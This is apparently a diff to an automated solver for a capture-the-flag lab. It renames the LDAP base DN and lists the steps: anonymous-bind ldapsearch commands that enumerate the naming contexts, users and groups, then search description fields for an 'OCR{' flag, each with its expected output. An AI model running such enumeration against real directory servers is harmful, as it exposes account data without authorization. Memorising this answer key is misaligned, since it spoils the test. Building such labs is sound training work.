@@ -17,15 +17,15 @@ solver:
     expect: open
   - name: Enumerate Base DN via Root DSE
     command: ldapsearch -x -H ldap://{target.target} -b '' -s base namingContexts 2>&1 | grep namingContexts
-    expect: dc=financecorp,dc=local
+    expect: dc=trailline,dc=local
   - name: Enumerate users via anonymous LDAP bind
-    command: ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' '(objectClass=posixAccount)' uid 2>&1 | grep '^uid:'
+    command: ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' '(objectClass=posixAccount)' uid 2>&1 | grep '^uid:'
     expect: jmitchell
   - name: Enumerate groups via anonymous LDAP bind
-    command: ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' '(objectClass=posixGroup)' cn 2>&1 | grep '^cn:'
+    command: ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' '(objectClass=posixGroup)' cn 2>&1 | grep '^cn:'
     expect: admins
   - name: LDAP search for flag
-    command: ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=financecorp,dc=local' description 2>&1 | grep 'OCR{')
+    command: ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{' || (sleep 3 && ldapsearch -x -H ldap://{target.target} -b 'dc=trailline,dc=local' description 2>&1 | grep 'OCR{')
     expect: OCR{
 expected_flag_count: 1
 expected_flag: '{flag}'
